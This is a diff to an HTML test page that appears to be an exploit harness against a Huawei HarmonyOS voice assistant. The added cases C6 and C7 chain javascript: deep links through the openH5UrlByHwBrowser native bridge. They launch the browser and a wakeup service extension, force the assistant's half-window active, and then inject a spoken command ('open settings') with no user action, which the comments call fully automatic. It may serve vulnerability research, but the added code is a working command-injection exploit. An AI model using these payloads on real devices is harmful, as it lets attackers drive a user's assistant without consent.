@@ -43,6 +43,8 @@
 <a id="c3" href="#">C3 合并（已知失败）</a>
 <a id="c4" href="#" class="key">C4 栈顶切换+悬浮窗+注入</a>
 <a id="c5" href="#" class="key">C5 轮询重试注入</a>
+<a id="c6" href="#" class="key">C6 后台方案（全自动）</a>
+<a id="c7" href="#">C7 仅验证 HalfPage 创建</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -174,6 +176,37 @@ T.c5 = 'javascript:'
 
 var c5el = document.getElementById('c5');
 if (c5el) { c5el.href = dl(h5(T.c5)); }
+
+// C6 🔴 后台方案（全自动，无需手动操作）
+// ① jumpDeepLink 启动浏览器 → 小艺 onBackground → setIsVoiceAbilityRunningTop(false)
+// ② jumpDeepLink(appType=service) 启动 WakeupServiceExtAbility → preloadHalfWindow 不被拦截
+//    → HalfPage 创建 → aboutToAppear:1617 setHalfActive(true)
+// ③ openH5UrlByHwBrowser('&text=...', 'recognize') → isHalfActive()=true → 事件发出
+T.c6 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=com.huawei.hmos.browser&abilityName=MainAbility') + ',' + codes('cct') + ');'
+  + 'setTimeout(function(){'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=WakeupServiceExtAbility&appType=service') + ',' + codes('cct') + ')'
+  + '},1000);'
+  + 'setTimeout(function(){'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&text=打开设置') + ',' + codes('recognize') + ')'
+  + '},3000)';
+
+// C7 仅验证 ①+②（不注入指令，观察 HalfPage 是否创建 / setHalfActive 是否置位）
+T.c7 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=com.huawei.hmos.browser&abilityName=MainAbility') + ',' + codes('cct') + ');'
+  + 'setTimeout(function(){'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=WakeupServiceExtAbility&appType=service') + ',' + codes('cct') + ')'
+  + '},1000)';
+
+['c6', 'c7'].forEach(function (k) {
+  var el = document.getElementById(k);
+  if (el) { el.href = dl(h5(T[k])); }
+});
 </script>
 
 </body>
